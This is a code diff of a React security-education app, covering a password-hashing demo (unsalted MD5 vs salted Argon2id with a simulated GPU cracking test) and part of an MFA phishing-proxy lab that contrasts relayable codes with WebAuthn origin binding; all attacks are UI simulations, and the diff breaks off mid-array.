-            <span className={progress.module1TestedCrack ? 'text-slate-200' : 'text-slate-400'}>
-              Run offline GPU cracking simulation
-            </span>
-          </div>
-          <div className="flex items-center gap-2 text-xs">
-            {progress.module1HardenedKdf ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
-            ) : (
-              <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
-            )}
-            <span className={progress.module1HardenedKdf ? 'text-slate-200' : 'text-slate-400'}>
-              Test passphrase (&ge;65 bits) with KDF cost &ge;12
-            </span>
-          </div>
+      {/* INTERACTIVE SVG ARCHITECTURE DIAGRAM */}
+      <div className="bg-slate-900 border border-slate-800 rounded-2xl p-4">
+        <div className="text-[11px] font-mono uppercase tracking-wider text-slate-400 mb-2 flex items-center justify-between">
+          <span>Live Cryptographic Pipeline Diagram</span>
+          <span className="text-cyan-400">Same Password Input → Two Storage Designs</span>
         </div>
+        <svg viewBox="0 0 860 210" className="w-full h-auto max-h-56 select-none">
+          <defs>
+            <marker id="arrow-rose" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1 L 10 5 L 0 9 z" fill="#f43f5e" />
+            </marker>
+            <marker id="arrow-emerald" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1 L 10 5 L 0 9 z" fill="#10b981" />
+            </marker>
+          </defs>
+
+          {/* Left: Alice & Bob Inputs */}
+          <rect x="16" y="24" width="160" height="62" rx="10" fill="#0f172a" stroke="#38bdf8" strokeWidth="1.5" />
+          <text x="96" y="48" textAnchor="middle" fill="#7dd3fc" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            Alice's Password
+          </text>
+          <text x="96" y="68" textAnchor="middle" fill="#e2e8f0" fontSize="11" fontFamily="monospace">
+            "{password.slice(0, 14) || 'empty'}"
+          </text>
+
+          <rect x="16" y="124" width="160" height="62" rx="10" fill="#0f172a" stroke="#38bdf8" strokeWidth="1.5" />
+          <text x="96" y="148" textAnchor="middle" fill="#7dd3fc" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            Bob's Password
+          </text>
+          <text x="96" y="168" textAnchor="middle" fill="#e2e8f0" fontSize="11" fontFamily="monospace">
+            "{password.slice(0, 14) || 'empty'}"
+          </text>
+
+          {/* Top Track: Unsafe MD5 */}
+          <line x1="176" y1="55" x2="268" y2="55" stroke="#f43f5e" strokeWidth="2" markerEnd="url(#arrow-rose)" />
+          <rect x="275" y="24" width="210" height="62" rx="10" fill="#1f121d" stroke="#f43f5e" strokeWidth="1.5" />
+          <text x="380" y="48" textAnchor="middle" fill="#fda4af" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            Fast MD5 (No Salt)
+          </text>
+          <text x="380" y="68" textAnchor="middle" fill="#f43f5e" fontSize="11" fontFamily="monospace">
+            100 Billion guesses/sec
+          </text>
+
+          <line x1="485" y1="55" x2="568" y2="55" stroke="#f43f5e" strokeWidth="2" markerEnd="url(#arrow-rose)" />
+          <rect x="575" y="20" width="268" height="70" rx="10" fill="#1f121d" stroke="#f43f5e" strokeWidth="1.5" />
+          <text x="709" y="42" textAnchor="middle" fill="#fda4af" fontSize="11" fontWeight="bold" fontFamily="monospace">
+            IDENTICAL HASHES LEAKED!
+          </text>
+          <text x="709" y="60" textAnchor="middle" fill="#fecdd3" fontSize="10" fontFamily="monospace">
+            Alice: {md5Hash.slice(0, 18)}...
+          </text>
+          <text x="709" y="76" textAnchor="middle" fill="#fecdd3" fontSize="10" fontFamily="monospace">
+            Bob:   {md5Hash.slice(0, 18)}...
+          </text>
+
+          {/* Bottom Track: Safe Argon2id + Salt */}
+          <line x1="176" y1="155" x2="268" y2="155" stroke="#10b981" strokeWidth="2" markerEnd="url(#arrow-emerald)" />
+          <rect x="275" y="124" width="210" height="62" rx="10" fill="#06281e" stroke="#10b981" strokeWidth="1.5" />
+          <text x="380" y="148" textAnchor="middle" fill="#6ee7b7" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            Argon2id + Unique Salt
+          </text>
+          <text x="380" y="168" textAnchor="middle" fill="#34d399" fontSize="11" fontFamily="monospace">
+            Cost={costFactor} (Slow &amp; Memory-Hard)
+          </text>
+
+          <line x1="485" y1="155" x2="568" y2="155" stroke="#10b981" strokeWidth="2" markerEnd="url(#arrow-emerald)" />
+          <rect x="575" y="120" width="268" height="70" rx="10" fill="#06281e" stroke="#10b981" strokeWidth="1.5" />
+          <text x="709" y="142" textAnchor="middle" fill="#6ee7b7" fontSize="11" fontWeight="bold" fontFamily="monospace">
+            COMPLETELY DIFFERENT HASHES
+          </text>
+          <text x="709" y="160" textAnchor="middle" fill="#a7f3d0" fontSize="10" fontFamily="monospace">
+            Alice: {aliceArgon.slice(0, 22)}...
+          </text>
+          <text x="709" y="176" textAnchor="middle" fill="#a7f3d0" fontSize="10" fontFamily="monospace">
+            Bob:   {bobArgon.slice(0, 22)}...
+          </text>
+        </svg>
       </div>
 
-      {/* INTERACTIVE PASSWORD INPUT & ENTROPY METER */}
+      {/* SIMPLE CONTROLS & COMPARISON */}
       <div className="grid grid-cols-1 lg:grid-cols-12 gap-6">
-        <div className="lg:col-span-7 bg-slate-900 border border-slate-800 rounded-xl p-5 space-y-4">
-          <div className="flex flex-wrap items-center justify-between gap-2">
-            <label className="text-xs font-mono uppercase tracking-wider text-slate-300 flex items-center gap-2">
+        {/* Left: Password & Cost Controls */}
+        <div className="lg:col-span-5 bg-slate-900 border border-slate-800 rounded-2xl p-5 space-y-4">
+          <div className="space-y-2">
+            <label className="text-xs font-bold uppercase tracking-wider text-slate-300 flex items-center gap-2">
               <Key className="w-4 h-4 text-cyan-400" />
-              Shared Candidate Password (Alice &amp; Bob)
+              Test Password (Shared by Alice &amp; Bob)
             </label>
-            <div className="flex flex-wrap gap-1.5">
-              {presets.map((p) => (
+            <div className="relative">
+              <input
+                type={showPassword ? 'text' : 'password'}
+                value={password}
+                onChange={(e) => {
+                  setPassword(e.target.value);
+                  setCrackResult('idle');
+                }}
+                className="w-full bg-slate-950 border border-slate-700 focus:border-cyan-400 rounded-xl px-4 py-2.5 pr-10 font-mono text-sm text-cyan-200 outline-none"
+              />
+              <button
+                type="button"
+                onClick={() => setShowPassword(!showPassword)}
+                className="absolute right-3 top-1/2 -translate-y-1/2 text-slate-400 hover:text-white"
+              >
+                {showPassword ? <EyeOff className="w-4 h-4" /> : <Eye className="w-4 h-4" />}
+              </button>
+            </div>
+
+            {/* Quick Presets */}
+            <div className="flex flex-wrap gap-1.5 pt-1">
+              {[
+                { label: 'Weak ("Summer2024!")', val: 'Summer2024!' },
+                { label: '4-Word Passphrase', val: 'correct-horse-battery-staple' }
+              ].map((p) => (
                 <button
                   key={p.label}
-                  onClick={() => setPassword(p.value)}
-                  className="px-2.5 py-1 text-[11px] font-mono rounded bg-slate-800 hover:bg-slate-700 text-slate-300 border border-slate-700 transition-colors"
+                  onClick={() => {
+                    setPassword(p.val);
+                    setCrackResult('idle');
+                  }}
+                  className="px-2.5 py-1 text-xs font-mono rounded-lg bg-slate-800 hover:bg-slate-700 text-slate-200 border border-slate-700"
                 >
                   {p.label}
                 </button>
@@ -641,338 +593,131 @@ function ModuleOnePasswordInspector({
             </div>
           </div>
 
-          <div className="relative">
-            <input
-              type={showPassword ? 'text' : 'password'}
-              value={password}
-              onChange={(e) => setPassword(e.target.value)}
-              placeholder="Type any password or passphrase..."
-              className="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-lg px-4 py-3 pr-12 font-mono text-sm sm:text-base text-cyan-200 outline-none transition-colors"
-            />
-            <button
-              type="button"
-              onClick={() => setShowPassword(!showPassword)}
-              className="absolute right-3 top-1/2 -translate-y-1/2 text-slate-400 hover:text-slate-200 p-1"
-              title={showPassword ? 'Hide password' : 'Show password'}
-            >
-              {showPassword ? <EyeOff className="w-4 h-4" /> : <Eye className="w-4 h-4" />}
-            </button>
-          </div>
-
-          {/* Entropy Bar & Metrics */}
-          <div className="space-y-2 pt-1">
-            <div className="flex items-center justify-between text-xs">
-              <span className="text-slate-400">
-                Estimated Keyspace Entropy:{' '}
-                <strong className="font-mono text-white">{analysis.entropyBits} bits</strong> (Pool:{' '}
-                {analysis.poolSize} chars)
+          {/* Entropy Readout */}
+          <div className="bg-slate-950 border border-slate-800 rounded-xl p-3 space-y-1.5">
+            <div className="flex justify-between text-xs">
+              <span className="text-slate-400">Password Strength:</span>
+              <span className={stats.entropyBits >= 65 ? 'text-emerald-400 font-bold' : 'text-amber-400 font-bold'}>
+                {stats.label} ({stats.entropyBits} bits)
               </span>
-              <span className={`font-semibold ${analysis.color}`}>{analysis.label}</span>
             </div>
-
-            <div className="w-full h-2.5 bg-slate-950 rounded-full overflow-hidden border border-slate-800">
+            <div className="w-full h-2 bg-slate-900 rounded-full overflow-hidden">
               <div
-                className={`h-full transition-all duration-300 ${analysis.barColor}`}
-                style={{ width: `${Math.min(100, (analysis.entropyBits / 100) * 100)}%` }}
+                className={`h-full transition-all ${stats.entropyBits >= 65 ? 'bg-emerald-500' : 'bg-amber-500'}`}
+                style={{ width: `${Math.min(100, (stats.entropyBits / 90) * 100)}%` }}
               />
             </div>
-
-            {analysis.isCommonBreached && (
-              <div className="flex items-center gap-2 text-xs text-rose-400 bg-rose-500/10 border border-rose-500/30 rounded-lg px-3 py-2">
-                <AlertTriangle className="w-4 h-4 shrink-0" />
-                <span>
-                  <strong>Breach Corpus Match:</strong> This password appears in known credential dumps. Attackers test it in the first 500 guesses regardless of character complexity.
-                </span>
-              </div>
-            )}
           </div>
-        </div>
 
-        {/* KDF TUNING & GPU CRACK ESTIMATOR CARD */}
-        <div className="lg:col-span-5 bg-slate-900 border border-slate-800 rounded-xl p-5 flex flex-col justify-between space-y-4">
-          <div className="space-y-3">
-            <div className="flex items-center justify-between">
-              <span className="text-xs font-mono uppercase tracking-wider text-slate-300 flex items-center gap-2">
-                <Sliders className="w-4 h-4 text-emerald-400" />
-                KDF Work Factor / Cost Tuning
-              </span>
-              <span className="font-mono text-xs px-2 py-0.5 rounded bg-emerald-500/10 text-emerald-300 border border-emerald-500/30">
-                Cost = {costFactor} (2^{costFactor} rounds)
-              </span>
+          {/* Argon2id Cost Slider */}
+          <div className="space-y-1.5">
+            <div className="flex justify-between text-xs">
+              <span className="text-slate-300 font-semibold">Argon2id Slowdown Cost</span>
+              <span className="font-mono text-emerald-400 font-bold">Cost = {costFactor}</span>
             </div>
-
             <input
               type="range"
               min={8}
-              max={16}
+              max={15}
               value={costFactor}
               onChange={(e) => setCostFactor(Number(e.target.value))}
               className="w-full accent-emerald-400 cursor-pointer"
             />
-            <div className="flex justify-between text-[11px] font-mono text-slate-500">
-              <span>8 (Fast/Weak)</span>
-              <span>12 (OWASP Baseline)</span>
-              <span>16 (High Security)</span>
+            <div className="flex justify-between text-[11px] text-slate-500 font-mono">
+              <span>8 (Fast)</span>
+              <span>12 (Recommended)</span>
+              <span>15 (Ultra-Slow)</span>
             </div>
-          </div>
-
-          <div className="grid grid-cols-2 gap-3 pt-1">
-            <div className="bg-slate-950/90 border border-rose-500/30 rounded-lg p-3">
-              <div className="text-[11px] text-rose-400 font-semibold uppercase">
-                Unsalted {fastAlgo} Crack Est.
-              </div>
-              <div className="font-mono text-sm font-bold text-white mt-1">
-                {analysis.fastCrackTime}
-              </div>
-              <div className="text-[10px] text-slate-500 mt-0.5">@ ~100 GH/s GPU Rig</div>
-            </div>
-
-            <div className="bg-slate-950/90 border border-emerald-500/30 rounded-lg p-3">
-              <div className="text-[11px] text-emerald-400 font-semibold uppercase">
-                Salted {kdfAlgo} Crack Est.
-              </div>
-              <div className="font-mono text-sm font-bold text-white mt-1">
-                {analysis.slowCrackTime}
-              </div>
-              <div className="text-[10px] text-slate-500 mt-0.5">
-                Cost {costFactor} Memory/CPU Bound
-              </div>
-            </div>
-          </div>
-        </div>
-      </div>
-
-      {/* SIDE-BY-SIDE DATABASE COMPARISON: users_v1 vs users_v2 */}
-      <div className="grid grid-cols-1 lg:grid-cols-2 gap-6">
-        {/* LEGACY TABLE: users_v1 */}
-        <div className="bg-slate-900 border border-rose-500/30 rounded-xl overflow-hidden flex flex-col">
-          <div className="bg-rose-950/30 border-b border-rose-500/30 px-4 py-3 flex items-center justify-between">
-            <div className="flex items-center gap-2">
-              <ShieldAlert className="w-4 h-4 text-rose-400" />
-              <span className="font-mono text-xs sm:text-sm font-bold text-rose-200">
-                Legacy Table: users_v1 (VULNERABLE)
-              </span>
-            </div>
-            <div className="flex items-center gap-1 bg-slate-950 p-0.5 rounded border border-slate-800">
-              {(['MD5', 'SHA-256'] as const).map((alg) => (
-                <button
-                  key={alg}
-                  onClick={() => setFastAlgo(alg)}
-                  className={`px-2 py-0.5 text-[11px] font-mono rounded ${
-                    fastAlgo === alg
-                      ? 'bg-rose-500/20 text-rose-300 border border-rose-500/40'
-                      : 'text-slate-400 hover:text-slate-200'
-                  }`}
-                >
-                  {alg}
-                </button>
-              ))}
-            </div>
-          </div>
-
-          <div className="p-4 space-y-3 flex-1">
-            <div className="text-xs text-slate-400">
-              Raw unsalted digests are deterministic. Notice how <strong>Alice</strong> and{' '}
-              <strong>Bob</strong> have the <span className="text-rose-400 font-semibold">exact same hash</span>, exposing password reuse immediately.
-            </div>
-
-            <div className="bg-slate-950 border border-slate-800 rounded-lg p-3 font-mono text-xs space-y-3 overflow-x-auto">
-              <div>
-                <div className="text-slate-500 text-[11px]">
-                  user: <span className="text-cyan-300">alice</span> | salt:{' '}
-                  <span className="text-rose-400">NULL</span>
-                </div>
-                <div className="text-rose-300 break-all mt-0.5">{fastDigest}</div>
-              </div>
-              <div className="border-t border-slate-800/80 pt-2">
-                <div className="text-slate-500 text-[11px]">
-                  user: <span className="text-cyan-300">bob</span> | salt:{' '}
-                  <span className="text-rose-400">NULL</span>
-                </div>
-                <div className="text-rose-300 break-all mt-0.5">{fastDigest}</div>
-              </div>
-            </div>
-
-            <div className="flex items-center gap-2 text-[11px] text-rose-300 bg-rose-500/10 border border-rose-500/20 rounded px-3 py-2">
-              <AlertTriangle className="w-4 h-4 shrink-0 text-rose-400" />
-              <span>
-                Collision Warning: Identical hashes allow a single rainbow-table lookup or GPU crack to compromise both accounts simultaneously.
-              </span>
-            </div>
-          </div>
-        </div>
-
-        {/* HARDENED TABLE: users_v2 */}
-        <div className="bg-slate-900 border border-emerald-500/30 rounded-xl overflow-hidden flex flex-col">
-          <div className="bg-emerald-950/30 border-b border-emerald-500/30 px-4 py-3 flex flex-wrap items-center justify-between gap-2">
-            <div className="flex items-center gap-2">
-              <ShieldCheck className="w-4 h-4 text-emerald-400" />
-              <span className="font-mono text-xs sm:text-sm font-bold text-emerald-200">
-                Hardened Table: users_v2 (PROTECTED)
-              </span>
-            </div>
-
-            <div className="flex items-center gap-2">
-              <button
-                onClick={regenerateSalts}
-                className="flex items-center gap-1 px-2 py-0.5 text-[11px] font-mono rounded bg-slate-800 hover:bg-slate-700 text-slate-300 border border-slate-700"
-                title="Generate new random cryptographic salts"
-              >
-                <RefreshCw className="w-3 h-3" />
-                Re-Salt
-              </button>
-              <div className="flex items-center gap-1 bg-slate-950 p-0.5 rounded border border-slate-800">
-                {(['bcrypt', 'argon2id'] as const).map((alg) => (
-                  <button
-                    key={alg}
-                    onClick={() => setKdfAlgo(alg)}
-                    className={`px-2 py-0.5 text-[11px] font-mono rounded ${
-                      kdfAlgo === alg
-                        ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
-                        : 'text-slate-400 hover:text-slate-200'
-                    }`}
-                  >
-                    {alg}
-                  </button>
-                ))}
-              </div>
-            </div>
-          </div>
-
-          <div className="p-4 space-y-3 flex-1">
-            <div className="text-xs text-slate-400">
-              Each user receives a unique cryptographically random salt combined with a memory/CPU-hard key derivation function.
-            </div>
-
-            <div className="bg-slate-950 border border-slate-800 rounded-lg p-3 font-mono text-xs space-y-3 overflow-x-auto">
-              <div>
-                <div className="text-slate-500 text-[11px]">
-                  user: <span className="text-cyan-300">alice</span> | salt:{' '}
-                  <span className="text-amber-300">{aliceSalt.slice(0, 12)}...</span>
-                </div>
-                <div className="text-emerald-300 break-all mt-0.5">{aliceKdfHash}</div>
-              </div>
-              <div className="border-t border-slate-800/80 pt-2">
-                <div className="text-slate-500 text-[11px]">
-                  user: <span className="text-cyan-300">bob</span> | salt:{' '}
-                  <span className="text-purple-300">{bobSalt.slice(0, 12)}...</span>
-                </div>
-                <div className="text-emerald-300 break-all mt-0.5">{bobKdfHash}</div>
-              </div>
-            </div>
-
-            <div className="flex items-center gap-2 text-[11px] text-emerald-300 bg-emerald-500/10 border border-emerald-500/20 rounded px-3 py-2">
-              <CheckCircle2 className="w-4 h-4 shrink-0 text-emerald-400" />
-              <span>
-                Unique Per-User Salts: Even with identical passwords, stored outputs are completely unrelated, defeating precomputed tables.
-              </span>
-            </div>
-          </div>
-        </div>
-      </div>
-
-      {/* OFFLINE GPU CRACKING ATTACK SIMULATOR */}
-      <div className="bg-slate-900 border border-slate-800 rounded-xl p-5 space-y-4">
-        <div className="flex flex-col sm:flex-row sm:items-center justify-between gap-4">
-          <div>
-            <h3 className="text-sm sm:text-base font-bold text-white flex items-center gap-2">
-              <Cpu className="w-4 h-4 text-amber-400" />
-              Offline GPU Hash-Cracking Benchmark (Hashcat Simulation)
-            </h3>
-            <p className="text-xs text-slate-400 mt-0.5">
-              Simulates an attacker who stole both database dumps running candidate guesses in parallel on an 8x RTX 4090 cracking rig.
-            </p>
           </div>
 
           <button
-            onClick={startCrackingSimulation}
-            className={`flex items-center justify-center gap-2 px-4 py-2.5 rounded-lg font-semibold text-xs sm:text-sm transition-all shadow-lg ${
-              isCracking
-                ? 'bg-rose-600 hover:bg-rose-500 text-white shadow-rose-600/20'
-                : 'bg-cyan-500 hover:bg-cyan-400 text-slate-950 shadow-cyan-500/20'
-            }`}
+            onClick={runCrackDemo}
+            className="w-full py-2.5 px-4 rounded-xl bg-cyan-500 hover:bg-cyan-400 text-slate-950 font-bold text-xs sm:text-sm flex items-center justify-center gap-2 transition-colors"
           >
-            {isCracking ? (
-              <>
-                <Square className="w-4 h-4 fill-current" />
-                Stop Cracking Rig
-              </>
-            ) : (
-              <>
-                <Play className="w-4 h-4 fill-current" />
-                Simulate Offline Cracking Attack
-              </>
-            )}
+            <Cpu className="w-4 h-4" />
+            Run GPU Crack Test
           </button>
         </div>
 
-        <div className="grid grid-cols-1 md:grid-cols-2 gap-4">
-          {/* Fast Hash Progress */}
-          <div className="bg-slate-950 border border-slate-800 rounded-lg p-4 space-y-2">
-            <div className="flex items-center justify-between text-xs">
-              <span className="font-mono text-slate-300">Target 1: users_v1 ({fastAlgo})</span>
-              {fastCracked ? (
-                <span className="px-2 py-0.5 rounded bg-rose-500/20 text-rose-300 font-mono font-bold border border-rose-500/40">
-                  CRACKED ({(crackElapsedMs / 1000).toFixed(2)}s)
-                </span>
-              ) : (
-                <span className="font-mono text-slate-400">
-                  {(fastGuessesTried / 1e9).toFixed(1)}B guesses tested
-                </span>
+        {/* Right: Side-by-Side Database Output */}
+        <div className="lg:col-span-7 grid grid-cols-1 sm:grid-cols-2 gap-4">
+          {/* Vulnerable MD5 Card */}
+          <div className="bg-slate-900 border border-rose-500/40 rounded-2xl p-4 flex flex-col justify-between space-y-3">
+            <div className="space-y-2">
+              <div className="flex items-center gap-2 text-rose-400 font-bold text-sm">
+                <ShieldAlert className="w-4 h-4" />
+                <span>Legacy DB: Unsalted MD5</span>
+              </div>
+              <p className="text-xs text-slate-400">
+                Without a random salt, Alice and Bob produce the <strong>exact same hash</strong>.
+              </p>
+              <div className="bg-slate-950 border border-slate-800 rounded-xl p-3 font-mono text-[11px] space-y-2">
+                <div>
+                  <span className="text-slate-500">alice:</span>
+                  <div className="text-rose-300 break-all">{md5Hash}</div>
+                </div>
+                <div>
+                  <span className="text-slate-500">bob:</span>
+                  <div className="text-rose-300 break-all">{md5Hash}</div>
+                </div>
+              </div>
+            </div>
+
+            <div className="bg-rose-950/30 border border-rose-500/30 rounded-xl p-3 text-xs">
+              <div className="text-rose-300 font-semibold">Estimated GPU Crack Time:</div>
+              <div className="font-mono text-sm font-bold text-white mt-0.5">{stats.fastTime}</div>
+              {crackResult === 'done' && (
+                <div className="text-[11px] text-rose-400 mt-1 font-mono">
+                  CRACKED! Plaintext "{password}" recovered.
+                </div>
               )}
             </div>
-            <div className="w-full h-2 bg-slate-900 rounded-full overflow-hidden">
-              <div
-                className={`h-full transition-all duration-100 ${
-                  fastCracked ? 'bg-rose-500 w-full' : 'bg-amber-400'
-                }`}
-                style={{
-                  width: fastCracked
-                    ? '100%'
-                    : `${Math.min(95, (fastGuessesTried / 1e11) * 100)}%`
-                }}
-              />
-            </div>
-            <p className="text-[11px] text-slate-400">
-              {fastCracked
-                ? `Plaintext recovered: "${password}". Both Alice and Bob are compromised.`
-                : 'GPU parallel cores evaluate billions of unsalted hashes per second.'}
-            </p>
           </div>
 
-          {/* Slow KDF Progress */}
-          <div className="bg-slate-950 border border-slate-800 rounded-lg p-4 space-y-2">
-            <div className="flex items-center justify-between text-xs">
-              <span className="font-mono text-slate-300">
-                Target 2: users_v2 ({kdfAlgo} cost={costFactor})
-              </span>
-              {slowCracked ? (
-                <span className="px-2 py-0.5 rounded bg-rose-500/20 text-rose-300 font-mono font-bold border border-rose-500/40">
-                  CRACKED (Weak Password!)
-                </span>
-              ) : (
-                <span className="font-mono text-emerald-400">
-                  {slowGuessesTried.toLocaleString()} guesses tested
-                </span>
+          {/* Hardened Argon2id Card */}
+          <div className="bg-slate-900 border border-emerald-500/40 rounded-2xl p-4 flex flex-col justify-between space-y-3">
+            <div className="space-y-2">
+              <div className="flex items-center justify-between">
+                <div className="flex items-center gap-2 text-emerald-400 font-bold text-sm">
+                  <ShieldCheck className="w-4 h-4" />
+                  <span>Modern DB: Salted Argon2id</span>
+                </div>
+                <button
+                  onClick={() => {
+                    setAliceSalt(generateRandomSalt(16));
+                    setBobSalt(generateRandomSalt(16));
+                  }}
+                  className="text-[11px] font-mono px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-slate-300 flex items-center gap-1"
+                >
+                  <RefreshCw className="w-3 h-3" /> New Salts
+                </button>
+              </div>
+              <p className="text-xs text-slate-400">
+                Unique random salts make Alice and Bob's stored hashes completely different.
+              </p>
+              <div className="bg-slate-950 border border-slate-800 rounded-xl p-3 font-mono text-[11px] space-y-2">
+                <div>
+                  <span className="text-slate-500">alice (salt={aliceSalt.slice(0, 6)}..):</span>
+                  <div className="text-emerald-300 break-all">{aliceArgon}</div>
+                </div>
+                <div>
+                  <span className="text-slate-500">bob (salt={bobSalt.slice(0, 6)}..):</span>
+                  <div className="text-emerald-300 break-all">{bobArgon}</div>
+                </div>
+              </div>
+            </div>
+
+            <div className="bg-emerald-950/30 border border-emerald-500/30 rounded-xl p-3 text-xs">
+              <div className="text-emerald-300 font-semibold">Estimated GPU Crack Time:</div>
+              <div className="font-mono text-sm font-bold text-white mt-0.5">{stats.slowTime}</div>
+              {crackResult === 'done' && (
+                <div className="text-[11px] text-emerald-400 mt-1 font-mono">
+                  {stats.isCommon
+                    ? 'Warning: Common passwords still fail—use a passphrase!'
+                    : 'SAFE! GPU rig throttled by Argon2id memory cost.'}
+                </div>
               )}
             </div>
-            <div className="w-full h-2 bg-slate-900 rounded-full overflow-hidden">
-              <div
-                className={`h-full transition-all duration-100 ${
-                  slowCracked ? 'bg-rose-500' : 'bg-emerald-500'
-                }`}
-                style={{
-                  width: slowCracked
-                    ? '100%'
-                    : `${Math.min(18, Math.max(2, (slowGuessesTried / 50000) * 100))}%`
-                }}
-              />
-            </div>
-            <p className="text-[11px] text-slate-400">
-              {slowCracked
-                ? 'Even with slow KDFs, breached/dictionary passwords fall quickly. Combine slow KDFs with breach checks & length!'
-                : 'Intentional computational friction throttles GPU throughput by orders of magnitude.'}
-            </p>
           </div>
         </div>
       </div>
@@ -981,1015 +726,496 @@ function ModuleOnePasswordInspector({
 }
 
 // ============================================================================
-// MODULE 2: MFA & ADVERSARY-IN-THE-MIDDLE (AiTM) PHISHING SIMULATOR
+// LAB 02: MFA & PHISHING PROXY SIMULATOR
 // ============================================================================
 
-function ModuleTwoMfaSimulator({
+function LabTwoMfaPhishing({
   progress,
   onMarkProgress
 }: {
   progress: LabCompletionState;
   onMarkProgress: (key: keyof LabCompletionState) => void;
 }) {
-  const [selectedMfa, setSelectedMfa] = useState<MfaMethod>('totp');
-  const [targetDomain, setTargetDomain] = useState<'phishing' | 'legitimate'>('phishing');
-  const [simStep, setSimStep] = useState<'idle' | 'credentials_sent' | 'mfa_sent' | 'complete'>('idle');
-  const [pushNumberApproved, setPushNumberApproved] = useState<boolean>(true);
+  const [mfaType, setMfaType] = useState<MfaMethod>('totp');
+  const [isPhishingSite, setIsPhishingSite] = useState<boolean>(true);
+  const [tested, setTested] = useState<boolean>(false);
 
-  const [totpSecondsLeft, setTotpSecondsLeft] = useState<number>(24);
-  const [totpCode, setTotpCode] = useState<string>('482 919');
+  const isBlocked = !isPhishingSite || mfaType === 'webauthn';
 
-  useEffect(() => {
-    const updateTotp = () => {
-      const epochSec = Math.floor(Date.now() / 1000);
-      const rem = 30 - (epochSec % 30);
-      setTotpSecondsLeft(rem);
-      const slice = Math.floor(epochSec / 30);
-      const codeNum = ((slice * 7919 + 104729) % 900000) + 100000;
-      const str = codeNum.toString();
-      setTotpCode(`${str.slice(0, 3)} ${str.slice(3)}`);
-    };
-    updateTotp();
-    const timer = setInterval(updateTotp, 1000);
-    return () => clearInterval(timer);
-  }, []);
-
-  useEffect(() => {
-    setSimStep('idle');
-  }, [selectedMfa, targetDomain, pushNumberApproved]);
-
-  const isPhishingDomain = targetDomain === 'phishing';
-  const activeUrl = isPhishingDomain
-    ? 'https://auth-lab-sso.example/login'
-    : 'https://sso.auth-lab.local/login';
-
-  const outcome = useMemo(() => {
-    if (!isPhishingDomain) {
-      return {
-        compromised: false,
-        title: 'Legitimate Session Established',
-        summary: 'User connected directly to sso.auth-lab.local with valid MFA. No proxy present.',
-        packetNote: 'Direct TLS connection to real SSO server.'
-      };
-    }
-
-    switch (selectedMfa) {
-      case 'sms':
-        return {
-          compromised: true,
-          title: 'SESSION HIJACKED (SMS OTP Relayed)',
-          summary:
-            'The AiTM reverse proxy forwarded the username, password, and 6-digit SMS code to sso.auth-lab.local in real time and stole the authenticated session cookie.',
-          packetNote: 'Attacker proxy captured SMS OTP + Session Cookie!'
-        };
-      case 'totp':
-        return {
-          compromised: true,
-          title: 'SESSION HIJACKED (TOTP Relayed Within 30s Window)',
-          summary:
-            'Even though TOTP codes expire every 30 seconds, the automated AiTM proxy relayed the code in <200ms to the real server and extracted the valid session token.',
-          packetNote: `TOTP code (${totpCode}) relayed in 140ms -> Session Cookie stolen!`
-        };
-      case 'push':
-        if (pushNumberApproved) {
-          return {
-            compromised: true,
-            title: 'SESSION HIJACKED (Number-Matching Relayed)',
-            summary:
-              'The attacker proxy displayed the real server’s matching number ("42") on the spoofed page. The tricked user tapped "42" on their phone, granting the attacker a valid session.',
-            packetNote: 'Push challenge "42" proxied & approved -> Session Cookie stolen!'
-          };
-        } else {
-          return {
-            compromised: false,
-            title: 'ATTACK MITIGATED (User Rejected Suspicious Prompt)',
-            summary:
-              'Because the user noticed the unfamiliar login location/domain and declined the push prompt, the session was not issued.',
-            packetNote: 'User denied MFA push -> Upstream login aborted.'
-          };
-        }
-      case 'webauthn':
-        return {
-          compromised: false,
-          title: 'ATTACK CRYPTOGRAPHICALLY BLOCKED (Origin Mismatch)',
-          summary:
-            'The browser’s WebAuthn API signed the challenge with origin "https://auth-lab-sso.example". The real SSO server rejected the signature because it strictly requires "https://sso.auth-lab.local".',
-          packetNote:
-            'WebAuthn clientDataJSON.origin ("auth-lab-sso.example") != "sso.auth-lab.local" -> REJECTED!'
-        };
-    }
-  }, [isPhishingDomain, selectedMfa, pushNumberApproved, totpCode]);
-
-  const runLoginSimulation = () => {
-    setSimStep('credentials_sent');
-    setTimeout(() => {
-      setSimStep('mfa_sent');
-    }, 650);
-    setTimeout(() => {
-      setSimStep('complete');
-      if (isPhishingDomain) {
-        if (outcome.compromised) {
-          onMarkProgress('module2TestedPhish');
-        } else if (selectedMfa === 'webauthn') {
-          onMarkProgress('module2BlockedWithFido');
-        }
+  const runLogin = () => {
+    setTested(true);
+    if (isPhishingSite) {
+      if (mfaType === 'webauthn') {
+        onMarkProgress('m2FidoBlocked');
+      } else {
+        onMarkProgress('m2PhishTested');
       }
-    }, 1350);
-  };
-
-  const mfaOptions: {
-    id: MfaMethod;
-    name: string;
-    resistance: string;
-    badgeColor: string;
-    desc: string;
-  }[] = [
-    {
-      id: 'sms',
-      name: '1. SMS One-Time Code',
-      resistance: 'Low Phishing Resistance',
-      badgeColor: 'text-rose-400 bg-rose-500/10 border-rose-500/30',
-      desc: 'Vulnerable to SIM swap, telecom interception, and real-time AiTM proxies.'
-    },
-    {
-      id: 'totp',
-      name: '2. TOTP Authenticator App',
-      resistance: 'Medium (Relayable)',
-      badgeColor: 'text-amber-400 bg-amber-500/10 border-amber-500/30',
-      desc: '6-digit rolling code rotates every 30s, but lacks cryptographic domain binding.'
-    },
-    {
-      id: 'push',
-      name: '3. Push + Number Matching',
-      resistance: 'Medium-High',
-      badgeColor: 'text-cyan-400 bg-cyan-500/10 border-cyan-500/30',
-      desc: 'Stops blind MFA fatigue, but proxies can still relay the matching digits to users.'
-    },
-    {
-      id: 'webauthn',
-      name: '4. FIDO2 / WebAuthn Passkey',
-      resistance: 'High (Phishing-Resistant)',
